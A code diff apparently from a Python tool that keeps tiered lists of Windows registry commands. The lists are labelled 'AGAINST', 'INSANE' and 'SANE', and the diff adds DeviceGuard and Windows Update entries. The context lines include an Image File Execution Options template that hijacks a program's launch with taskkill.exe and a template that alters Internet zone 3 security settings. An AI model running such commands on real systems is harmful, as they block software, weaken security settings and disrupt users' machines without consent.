@@ -254,9 +254,15 @@ TIER2_AGAINST = [
     'reg delete "HKEY_CURRENT_USER\\Control Panel\\Keyboard" /va /f',
 ]
 TIER2_INSANE = [
+    'reg add "HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\DeviceGuard" /v "Unlocked" /t REG_DWORD /d "1" /f',
+    'reg add "HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\WindowsUpdate\\UX\\Settings" /v "UxOption" /t REG_DWORD /d "1" /f',
+    'reg add "HKEY_LOCAL_MACHINE\\Software\\Policies\\Microsoft\\Windows\\DriverSearching" /v "DriverServerSelection" /t REG_DWORD /d "1" /f',
     'reg add "HKEY_LOCAL_MACHINE\\SOFTWARE\\t" /v "theirs" /t REG_DWORD /d "2" /f',
 ]
-TIER2_SANE = []
+TIER2_SANE = [
+    'reg add "HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\DeviceGuard" /v "Unlocked" /t REG_DWORD /d "0" /f',
+    'reg add "HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\WindowsUpdate\\UX\\Settings" /v "UxOption" /t REG_DWORD /d "0" /f',
+]
 T2_NTP = 'reg add "HKEY_LOCAL_MACHINE\\SOFTWARE\\Policies\\Microsoft\\W32time\\TimeProviders\\NtpClient" /v "%s" /t REG_DWORD /d "%s" /f'
 T2_IFEO = 'reg add "HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\%s.exe" /v "Debugger" /t REG_SZ /d "%%%s%%\\System32\\taskkill.exe" /f'
 T2_ZONE = 'reg add "HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\\Zones\\3" /v "%s" /t REG_DWORD /d "%s" /f'
